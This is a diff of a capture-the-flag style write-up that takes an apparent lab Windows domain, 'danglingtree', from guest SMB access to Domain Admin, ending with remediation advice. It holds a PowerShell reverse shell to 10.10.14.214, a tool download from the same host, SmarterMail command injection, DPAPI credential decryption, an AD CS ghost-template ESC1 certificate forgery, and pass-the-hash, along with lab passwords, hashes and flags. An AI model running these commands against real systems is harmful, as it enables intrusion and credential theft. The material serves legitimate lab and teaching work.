-### D4. Force the template into a known-vulnerable config
-```bash
-# certipy can rewrite the template to the default vulnerable profile (arbitrary SAN, client-auth).
-certipy-ad template -u jake.h@danglingtree.htb -p 'NewPass@2025!' -dc-ip 10.129.7.198 \
-  -template EmployeeAuthTemplate -save-old   # -save-old lets you restore it afterwards
-```
-
-### D5. Verify it's now an ESC1 vector
-```bash
-certipy-ad find -u jake.h@danglingtree.htb -p 'NewPass@2025!' -dc-ip 10.129.7.198 \
-  -vulnerable -stdout | grep -iA15 EmployeeAuthTemplate
-# Should report ESC1 and that Authenticated Users can enroll.
-```
-
-### D6. Request an Administrator certificate (the actual ESC1)
-```bash
-# Fix Kerberos clock skew first (box is ~7h off):
-sudo ntpdate 10.129.7.198          # or: sudo rdate -n 10.129.7.198
-# Domain SID (for reference / some requests):
-rpcclient -U 'jake.h%NewPass@2025!' 10.129.7.198 -c 'lsaquery'
-
-# Request the cert "as" Administrator by supplying the SAN ourselves:
-certipy-ad req -u jake.h@danglingtree.htb -p 'NewPass@2025!' -dc-ip 10.129.7.198 \
-  -ca danglingtree-DC-CA -template EmployeeAuthTemplate \
-  -upn administrator@danglingtree.htb -sid S-1-5-21-4220238332-57023728-1129110646-500
-# -> saves administrator.pfx
-```
-
-### D7. PKINIT: turn the cert into a TGT + the NT hash
-```bash
-certipy-ad auth -pfx administrator.pfx -dc-ip 10.129.7.198 -domain danglingtree.htb
-# -> writes administrator.ccache (Kerberos TGT) AND prints the Administrator NT hash:
-#    [*] Got hash for 'administrator@danglingtree.htb': aad3b...:<NTHASH>
+# revshell.ps1 -> base64 -> revshell.b64 (TCPClient back to 10.10.14.214:4444)
+python3 wac_rce.py 'anderson.w' 'R3dT3am@Acc3ss#01' \
+  "Start-Process powershell -WindowStyle Hidden -ArgumentList '-nop -enc $(cat revshell.b64)'"
+# -> reverse shell as danglingtree\anderson.w
 ```
 
 ---
 
-## Part E — Domain Admin shell + flags
+## 5. Stage 3 — SmarterMail → `svc_mail` → `noah.b`
 
-### E1. Pass-the-Hash to SYSTEM
+On disk the box runs **SmarterMail** (`C:\SmarterMail`). `netstat` from the anderson.w shell shows
+SMTP(25)/POP3(110)/IMAP(143)/587/XMPP(5222) and the admin web on **17017**, all bound to
+`127.0.0.1`. Pivot in with chisel:
+
 ```bash
-impacket-psexec -hashes :<ADMIN_NTHASH> administrator@10.129.7.198
-# or Pass-the-Ticket with the ccache:
-KRB5CCNAME=administrator.ccache impacket-psexec -k -no-pass administrator@dc.danglingtree.htb
-# -> C:\Windows\system32> whoami  ->  nt authority\system
-```
-Quick alternatives to verify / dump everything:
-```bash
-nxc smb 10.129.7.198 -u administrator -H <ADMIN_NTHASH>                 # [+] (Pwn3d!)
-nxc smb 10.129.7.198 -u administrator -H <ADMIN_NTHASH> --sam --lsa     # dump local secrets
-impacket-secretsdump -hashes :<ADMIN_NTHASH> administrator@10.129.7.198 # full DCSync
+# Kali:    chisel server -p 8080 --reverse
+# Windows: C:\programdata\chisel.exe client 10.10.14.214:8080 R:17017:127.0.0.1:17017
 ```
 
-### E2. Grab the flags
-In the psexec shell (or via `nxc ... -X`):
-```cmd
-type C:\Users\Administrator\Desktop\root.txt
-dir /s /b C:\Users\*user.txt
-type C:\Users\noah.b\Desktop\user.txt
+### 5.1 Anonymous password reset (CVE-2026-23760)
+
+Fingerprint the version (anonymous): `GET /api/v1/licensing/about` → build **9504**, vulnerable to
+CVE-2026-23760 / CVE-2026-24423.
+
+**Root cause:** an unauthenticated endpoint lets anyone force-set a mailbox password without knowing
+the old one. Abuse it to take over the service account seen earlier in RID enumeration:
+
+```
+svc_mail  ->  password reset to  R3dT3am@Acc3ss#01   (anonymous)
+```
+
+### 5.2 Volume-Mount command execution → shell as `svc_mail`
+
+Logged into the SmarterMail admin UI as `svc_mail`: **Settings → Volume Mounts** has a free-text
+**"Volume Mount Command"** that the service executes **as its own (service) account** when the volume
+is mounted.
+
+**Root cause:** attacker-controlled OS command executed by a privileged service, with no validation —
+a command-injection-by-design feature. Point it at an encoded PowerShell reverse shell:
+
+```
+Mount Path:            C:\Windows\Temp\mailmount
+Volume Mount Command:  powershell -e <base64 TCPClient reverse shell to 10.10.14.214:6666>
+```
+
+Saving the volume fires the command → shell as `svc_mail`, which can now read `C:\SmarterMail\...`.
+
+### 5.3 Leaking `noah.b` via the `.bak` domain re-attach
+
+`svc_mail` can read `C:\SmarterMail\Domains\danglingtree.htb.bak\Users\` — a **backup copy** of the
+mail domain holding mailboxes for `amelia.r, emma.s, liam.m, noah.b, oliver.t, sophia.k, svc_mail`.
+
+**Root cause:** SmarterMail stores each user's mailbox password in a form the server can reveal in
+its own admin UI. By **detaching** the live `danglingtree.htb` domain and **attaching the backup**
+`C:\SmarterMail\Domains\danglingtree.htb.bak` in its place, the admin UI lists the `.bak` accounts
+and their passwords:
+
+```
+noah.b : RiverDragon#Storm25
+```
+
+```bash
+nxc smb danglingtree.htb -u noah.b -p 'RiverDragon#Storm25'   # [+] valid
+```
+
+### 5.4 Shell as `noah.b` (no WinRM/RDP) → `user.txt`
+
+No WinRM and no interactive RDP for this user, so spawn a logon with **RunasCs** from the `svc_mail`
+shell:
+
+```powershell
+Invoke-WebRequest http://10.10.14.214:1234/RunasCs.exe -OutFile C:\programdata\RunasCs.exe
+C:\programdata\RunasCs.exe noah.b RiverDragon#Storm25 powershell.exe -r 10.10.14.214:5555 --bypass-uac
+# -> shell as noah.b -> type C:\Users\noah.b\Desktop\user.txt
 ```
 
 ---
 
-## Setup reminders
-- `echo "10.129.7.198 danglingtree.htb dc.danglingtree.htb DC" | sudo tee -a /etc/hosts`  (certipy/PKINIT need name resolution)
-- Clock skew ~7h → `sudo ntpdate 10.129.7.198` or `faketime` before Kerberos steps.
+## 6. Stage 4 — DPAPI: recover `alex.o` from `noah.b`
+
+`noah.b` has no obvious ACL path to root, **but** Windows Credential Manager holds a saved domain
+credential:
+
+```powershell
+cmdkey /list        # -> stored credential for danglingtree\alex.o, scoped to PC01.danglingtree.htb
+```
+
+**Root cause:** the plaintext of a saved credential is DPAPI-encrypted and recoverable offline given
+(a) the user's **master key**, which is itself unlocked by that user's password + SID, and (b) the
+**credential blob**. Both live under `noah.b`'s profile, so `noah.b` can decrypt `alex.o`'s stored
+secret.
+
+Exfiltrate the two artifacts (SMB share back to Kali) and decrypt:
+
+```bash
+# Windows side: copy masterkey + credential blob to an impacket-smbserver share
+#   %APPDATA%\Microsoft\Protect\<SID>\<masterkey-guid>
+#   %APPDATA%\Microsoft\Credentials\<blob>
+
+impacket-dpapi masterkey -file <masterkey-guid> \
+  -password 'RiverDragon#Storm25' \
+  -sid S-1-5-21-4220238332-57023728-1129110646-1602
+#   -> decrypted key: 0x7120d9adb3b8...
+
+impacket-dpapi credential -file <blob> -key '0x7120d9adb3b8...'
+#   -> alex.o : SunsetMountainPeak@2025
+```
+
+```bash
+nxc smb danglingtree.htb -u alex.o -p 'SunsetMountainPeak@2025'   # [+] valid
+```
 
 ---
 
-# ============================================================
-# LESSONS & GOTCHAS  (read first next session)
-# ============================================================
+## 7. Stage 5 — ACL abuse: `alex.o` force-resets `jake.h`
 
-## Credentials/state in hand (as of last session)
-- anderson.w : R3dT3am@Acc3ss#01      (from IT share PDF; SID ...-2601)
-- alex.o     : SunsetMountainPeak@2025 (DPAPI; member of SUPPORT-IT)
-- jake.h     : J@keH4rvest!Winter2026xZ (we reset it; groups: DevOps_PKI, Template_Editors, Helpdesk_Cert_Support)
-- Domain SID : S-1-5-21-4220238332-57023728-1129110646   (Administrator = ...-500)
-- CA         : danglingtree-DC-CA  on dc.danglingtree.htb
-- Ghost template objects we CREATED (owned by jake.h, ESC1): EmployeeAuthTemplate (OID ...174.1.3001),
-  RemoteAccessVPN (OID ...174.1.1337), VPNUserTemplate (OID ...174.1.1337).  OID objects created under CN=OID.
-- Scripts in scratchpad: create_ghost.py, fix_oid.py, recreate.py, fix2.py, grab.ps1, req_loop.sh, krb5.conf
+`alex.o` is a member of **Support-IT**, which holds **ForceChangePassword** over `jake.h`:
 
-## RESUME CHECKLIST (box must be UP first: `ping 10.129.7.198`)
-1. Re-validate creds (IP may change on respawn): `nxc smb <IP> -u jake.h -p 'J@keH4rvest!Winter2026xZ'`
-   - If the box was RESET, all our AD changes are gone → redo: alex.o->jake.h reset, then template injection.
-2. Preferred finish = ESC4 (no CA reload): test if jake.h can write an EXISTING enabled template
-   (Template_Editors). If yes: `certipy-ad template ... -template <T> -write-default-configuration` then req.
-3. Fallback = ghost ESC1: already injected; blocked only by CA cache reload (see gotcha #4).
-4. Then: certipy req (admin UPN+SID) -> certipy auth (PKINIT, NT hash) -> psexec PtH -> flags.
+```bash
+nxc ldap danglingtree.htb -u alex.o -p 'SunsetMountainPeak@2025' \
+    --query "(sAMAccountName=alex.o)" "memberOf"
+#   memberOf: CN=support-it,CN=Users,DC=danglingtree,DC=htb
+```
 
-## GOTCHAS LEARNED THE HARD WAY
-1. **RDP as a low-priv user failed entirely with FreeRDP 3.31.1 (xfreerdp3).**
-   - Server 2025 NLA: xfreerdp3 tried Kerberos (realm derived as 'LOCAL' w/o /d), hung, then NTLM was
-     RESET by the server ("BIO_read system error 104 / ERRCONNECT_CONNECT_TRANSPORT_FAILED").
-   - `/auth-pkg-list:none,ntlm` forced NTLM (Kerberos errors vanished) but server STILL reset after TLS.
-   - nxc rdp shows [+] (NLA cred check ok) but that does NOT mean xfreerdp will connect.
-   - DID NOT crack it headlessly. To try next time: the v2 `xfreerdp` binary (worked on another HTB box),
-     Remmina, or rdesktop. BUT: RDP is only needed to *obtain* alex.o via DPAPI; everything after alex.o
-     is pure CLI, so if alex.o is known, skip RDP entirely.
-   - Clock skew was ~+7h (DC ahead). Kerberos needs <5min skew; validated with
-     `KRB5_CONFIG=krb5.conf faketime -f '+7h' impacket-getTGT ...` (got a TGT). faketime/hosts/krb5.conf
-     all needed for any Kerberos-based client. FreeRDP ignores KRB5_CONFIG env (reads /etc/krb5.conf).
-2. **Launching GUI/background procs from the agent sandbox is unreliable** (setsid &, run_in_background
-   both died with empty logs / exit 1). Bounded foreground (`timeout 15 xfreerdp3 ...`) DID capture logs.
-   For the user's own RDP, have THEM run it in their terminal.
-3. **bloodyAD 2.5.7 crashes on Python 3.14** (asyncio.run traceback) for WRITE ops like `set password`.
-   READ ops (get object/search/writable) work fine. For password reset use samba instead:
-   `net rpc password "jake.h" '<new>' -U "danglingtree.htb/alex.o%<pass>" -S dc.danglingtree.htb`
-4. **net rpc password enforces domain password policy** — first weak-ish try was rejected
-   ("does not meet length, complexity, or history"). Use a long complex pw (we used J@keH4rvest!Winter2026xZ).
-   Harmless `net: Ignoring /etc/krb5.conf:7: missing =` warnings (samba dislikes the `{ kdc = ... }` line) — ignorable.
-5. **ADCS ghost-template ESC1 blocked by CA template CACHE** — the real time-sink:
-   - CA publishes names in `certificateTemplates` (incl. ghosts EmployeeAuthTemplate/RemoteAccessVPN/
-     VPNUserTemplate) but caches the TEMPLATE OBJECTS at certsvc startup. Objects created later are NOT
-     offered until the CA reloads -> every `certipy req` = `0x80094800 CERTSRV_E_UNSUPPORTED_CERT_TYPE`.
-   - Proven it is NOT an OID collision (gave EmployeeAuthTemplate a unique OID ...174.1.3001; still unsupported).
-   - Sanity check that the CA itself works: requesting stock `User` as jake.h succeeds and returns a pfx.
-   - jake.h CANNOT force a reload: no ManageCA (`certipy ca -enable-template` = Access denied), and no write
-     to the CA enrollment object's certificateTemplates (insufficientAccessRights).
-   - Reload triggers are: certsvc restart (admin) OR a change to the enrollment object's certificateTemplates
-     (ManageCA). Neither available to jake.h.
-   - => Next session: prefer ESC4 on an ALREADY-CACHED template (Template_Editors write) which needs no reload;
-     OR check whether the box auto-reloads on a timer (leave req_loop.sh running); OR get ManageCA.
-6. **ACL object ownership nuance**: jake.h has CREATE_CHILD on CN=Certificate Templates & CN=OID (can ADD
-   objects) and is OWNER of what it creates, but the objects' copied DACL did NOT grant jake.h WRITE_PROP,
-   so modifying their attributes first failed. As owner jake.h has implicit WRITE_DAC -> add an
-   ACCESS_ALLOWED_ACE (Everyone/jake GenericAll 0x000F01FF) to nTSecurityDescriptor (impacket ldaptypes,
-   sdflags=0x04), THEN property writes succeed. Working code: fix2.py. (First attempt crashed because the
-   ACE was built as ACCESS_ALLOWED_ACE directly instead of wrapping in ldaptypes.ACE(); fix2.py is correct.)
-7. **High VPN latency (~380ms)** causes frequent `NT_STATUS_IO_TIMEOUT` / NETBIOS timeouts / LDAPS
-   handshake timeouts / "no route to host". Wrap smbclient/nxc/certipy/ldap calls in retry loops with -t 60-120.
-8. **bloodhound-python needs working DNS** — it timed out resolving via the DC (`-ns 10.129.7.198`).
-   bloodyAD `get writable` / `get object --attr memberOf` was the reliable headless substitute for ACL/group hunting.
-9. **Foreground `sleep` is blocked in the agent harness** (exit 144). Use retry loops with `timeout`,
-   or put sleeps inside a run_in_background job.
+**Root cause:** a delegated-helpdesk ACL (`User-Force-Change-Password` extended right) that lets
+Support-IT reset passwords *without knowing the current one*. Reset `jake.h`:
 
-## ONE-LINE PATH SUMMARY
-guest SMB -> IT share -> RoE PDF (anderson.w) -> DPAPI (alex.o) -> ForceChangePassword (jake.h)
--> ADCS ESC1/ESC4 via jake.h's PKI groups -> admin cert -> PKINIT NT hash -> psexec SYSTEM -> flags.
+```bash
+# sync clock first (see §1.2) — RPC password reset also uses Kerberos
+impacket-changepasswd danglingtree.htb/jake.h@10.129.6.211 \
+  -newpass 'NewPass@123' \
+  -altuser danglingtree.htb/alex.o -altpass 'SunsetMountainPeak@2025' -reset
+# [*] Password was changed successfully.
+
+nxc smb danglingtree.htb -u jake.h -p 'NewPass@123'   # [+] valid
+```
+
+---
+
+## 8. Stage 6 — ADCS ESC7 → ESC4 → ESC1 (the ghost template)
+
+`jake.h` is the pivot into AD CS. Its (nested) group memberships:
+
+```bash
+bloodyAD -u jake.h -p 'NewPass@123' -d danglingtree.htb --host 10.129.6.211 \
+         get object jake.h --attr memberOf
+#   DevOps_PKI ; Template_Editors ; Helpdesk_Cert_Support
+```
+
+certipy shows the CA and the ESC7 primitive:
+
+```bash
+certipy-ad find -u jake.h@danglingtree.htb -p 'NewPass@123' -dc-ip 10.129.6.211 -vulnerable -stdout
+#   CA Name : danglingtree-DC-CA
+#     ManageCertificates : DANGLINGTREE.HTB\Helpdesk_Cert_Support   <-- ESC7
+#   [!] ESC7 : User has dangerous permissions.
+```
+
+### 8.1 The key observation: "ghost" templates
+
+The CA **references** templates that do not exist as AD objects:
+
+```bash
+certipy-ad ca -u jake.h@danglingtree.htb -p 'NewPass@123' \
+  -ca 'danglingtree-DC-CA' -target dc.danglingtree.htb -dc-ip 10.129.6.211 -list-templates
+#   Enabled templates include: RemoteAccessVPN, EmployeeAuthTemplate, VPNUserTemplate, ...
+```
+
+```bash
+bloodyAD -u jake.h -p 'NewPass@123' -d danglingtree.htb --host 10.129.6.211 \
+  get search --base "CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,DC=danglingtree,DC=htb" \
+  --filter "(cn=EmployeeAuthTemplate)" --attr cn
+#   NoResultError: No object found  <-- the AD object is MISSING
+```
+
+**Root cause of the chain.** `EmployeeAuthTemplate` is *published on the CA* (its name is in the CA's
+`CertificateTemplates` list) but has **no backing object** in the Configuration partition. The CA
+will happily issue from it the moment a matching object appears. `jake.h` ∈ **Template_Editors** has
+`CreateChild` on the Certificate Templates container, so Jake can **materialise the ghost** as an
+object he fully controls — and define it as ESC1 (enrollee-supplies-subject) from the start:
+
+```
+ESC7 (jake can ManageCertificates on CA)
+  └─► ESC4 (Template_Editors -> create the template object; owner => implicit WriteDACL)
+        └─► ESC1 (ENROLLEE_SUPPLIES_SUBJECT + Client-Auth EKU + no approval)
+```
+
+### 8.2 Create the ghost as an ESC1 template
+
+`scripts/create_template_esc1.py` binds over LDAPS as `jake.h` and adds a `pKICertificateTemplate`
+with the ESC1-critical attributes:
+
+- `msPKI-Certificate-Name-Flag: 1` → **ENROLLEE_SUPPLIES_SUBJECT** (the requester chooses the SAN/UPN)
+- `msPKI-Enrollment-Flag: 0` → **no manager approval**
+- `msPKI-RA-Signature: 0` → **no authorized signatures**
+- `pKIExtendedKeyUsage / msPKI-Certificate-Application-Policy: 1.3.6.1.5.5.7.3.2` → **Client Authentication** (usable for PKINIT)
+- a valid `msPKI-Cert-Template-OID` (+ a matching `msPKI-Enterprise-Oid` object) so the CA resolves it
+
+```bash
+python3 -I scripts/create_template_esc1.py
+#   [*] Bind: success
+#   [*] OID: 1.3.6.1.4.1.311.21.8.17646391.25123828
+#   [*] Create template: success
+#   [*] Create OID object: success
+```
+
+### 8.3 Take ownership → GenericAll → write ESC1 config
+
+Because `jake.h` **created** the object, Jake is its **Owner**, and an owner implicitly holds
+`WriteDACL` — no higher privilege needed to rewrite the DACL. Grant self `GenericAll`, then let
+certipy stamp the canonical ESC1 security descriptor (Authenticated Users = Enroll):
+
+```bash
+TDN="CN=EmployeeAuthTemplate,CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,DC=danglingtree,DC=htb"
+
+bloodyAD -u jake.h -p 'NewPass@123' -d danglingtree.htb --host 10.129.6.211 add genericAll "$TDN" "jake.h"
+#   [+] jake.h has now GenericAll on CN=EmployeeAuthTemplate,...
+
+certipy-ad template -u jake.h@danglingtree.htb -p 'NewPass@123' \
+  -dc-ip 10.129.6.211 -target dc.danglingtree.htb \
+  -template EmployeeAuthTemplate -write-default-configuration -force
+#   [*] Successfully updated 'EmployeeAuthTemplate'
+```
+
+Verify it now lights up as ESC1 and is still published on the CA:
+
+```bash
+certipy-ad find -u jake.h@danglingtree.htb -p 'NewPass@123' -dc-ip 10.129.6.211 -vulnerable -stdout
+#   Template Name : EmployeeAuthTemplate
+#   Enrollee Supplies Subject : True
+#   [!] ESC1 : Enrollee supplies subject and template allows client authentication.
+```
+
+> If the ghost had *not* already been in the CA's enabled list, publish it from a true interactive
+> logon (avoids the reverse-shell double-hop, and dodges a `-enable-template` bug in certipy 5.1.0):
+> `RunasCs.exe jake.h 'NewPass@123' 'certutil -config "dc.danglingtree.htb\danglingtree-DC-CA" -SetCATemplates +EmployeeAuthTemplate' --remote-impersonation --logon-type 8`
+> On this run it was already enabled, so this step was unnecessary.
+
+---
+
+## 9. Stage 7 — Request Administrator cert → NT hash → Domain Admin
+
+Derive the built-in Administrator SID from the domain SID (RID `500`), then request a cert with an
+arbitrary SAN/SID — the essence of ESC1:
+
+```
+Domain SID     : S-1-5-21-4220238332-57023728-1129110646
+Administrator  : S-1-5-21-4220238332-57023728-1129110646-500
+```
+
+```bash
+sudo ntpdate 10.129.6.211     # re-sync — PKINIT is the most skew-sensitive step
+
+certipy-ad req -u jake.h@danglingtree.htb -p 'NewPass@123' \
+  -dc-ip 10.129.6.211 -target dc.danglingtree.htb \
+  -ca 'danglingtree-DC-CA' -template 'EmployeeAuthTemplate' \
+  -upn 'administrator@danglingtree.htb' \
+  -sid 'S-1-5-21-4220238332-57023728-1129110646-500'
+#   [*] Got certificate with UPN 'administrator@danglingtree.htb'
+#   [*] Wrote certificate and private key to 'administrator.pfx'
+```
+
+PKINIT with the cert → TGT → **UnPAC-the-hash** gives Administrator's NT hash:
+
+```bash
+certipy-ad auth -pfx administrator.pfx -dc-ip 10.129.6.211 \
+  -username administrator -domain danglingtree.htb
+#   [*] Got TGT
+#   [*] Got hash for 'administrator@danglingtree.htb':
+#       aad3b435b51404eeaad3b435b51404ee:8cacb3a97e460c65d105ca7cd9913925
+```
+
+Pass-the-Hash as Domain Admin and read both flags:
+
+```bash
+H="aad3b435b51404eeaad3b435b51404ee:8cacb3a97e460c65d105ca7cd9913925"
+
+nxc smb danglingtree.htb -u Administrator -H "$H" \
+  -x "type C:\Users\Administrator\Desktop\root.txt"
+#   [+] ...\Administrator (Pwn3d!)
+#   b86bb23bcae4917153f111586ea4b2bd
+
+nxc smb danglingtree.htb -u Administrator -H "$H" \
+  -x 'cmd /c "for /r C:\Users %i in (user.txt) do @if exist %i type %i"'
+#   96921d023a9df87184ce2f6067b019c8   (C:\Users\noah.b\Desktop\user.txt)
+```
+
+`impacket-psexec -hashes "$H" danglingtree.htb/Administrator@10.129.6.211` gives the equivalent
+interactive `NT AUTHORITY\SYSTEM` shell.
+
+---
+
+## 10. Remediation
+
+1. **Anonymous SMB / creds in shares** — disable anonymous & guest SMB access; never store
+   provisioning credentials in share-hosted documents; rotate the leaked `anderson.w` secret.
+2. **Windows Admin Center (CVE-2026-26119)** — patch WAC; do not rely on UI-layer RBAC. Enforce
+   authorization server-side on `/api/services/WinREST/.../invokeCommand`, and restrict who can reach
+   port 6600.
+3. **SmarterMail (CVE-2026-23760 / 24423)** — patch past build 9504; remove the anonymous
+   password-reset path; treat the Volume-Mount "command" field as the remote-code-execution primitive
+   it is (restrict/disable it), and run the service as a low-privilege, non-reusable account.
+4. **Mailbox password disclosure** — do not keep a `.bak` copy of a live mail domain on disk
+   containing recoverable passwords; never reuse directory passwords for mail accounts.
+5. **DPAPI / Credential Manager** — avoid storing domain credentials (`alex.o`) in another user's
+   Credential Manager; prefer gMSAs / LAPS / Credential Guard.
+6. **ACL hygiene** — scope `ForceChangePassword` (Support-IT → jake.h) tightly and monitor for
+   `User-Force-Change-Password` abuse.
+7. **AD CS (ESC7/ESC4/ESC1)** — the decisive flaw. **Remove orphaned "ghost" template names from the
+   CA's published list** (`certutil -SetCATemplates`), so a created object can't silently become
+   issuable. Tightly restrict `CreateChild` on the Certificate Templates container
+   (no `Template_Editors`-style delegation), remove `ManageCertificates` from helpdesk groups, and
+   never ship templates with `ENROLLEE_SUPPLIES_SUBJECT` + Client-Auth EKU + no approval. Enable the
+   strong certificate-SID mapping enforcement (KB5014754) so arbitrary-SAN certs cannot impersonate
+   Administrator.
+
+---
+
+## Appendix — files in this folder
+
+- `scripts/create_template_esc1.py` — creates the ESC1 ghost `EmployeeAuthTemplate` object via LDAPS as jake.h
+- `administrator.pfx` / `administrator.ccache` — issued Administrator cert + TGT
+- `EmployeeAuthTemplate.json` — certipy's backup of the template config before overwrite
+- `dangling_allports.txt` — nmap all-ports output
+- `DanglingTree_RoE_Assessment.pdf` — the RoE doc looted from the IT share
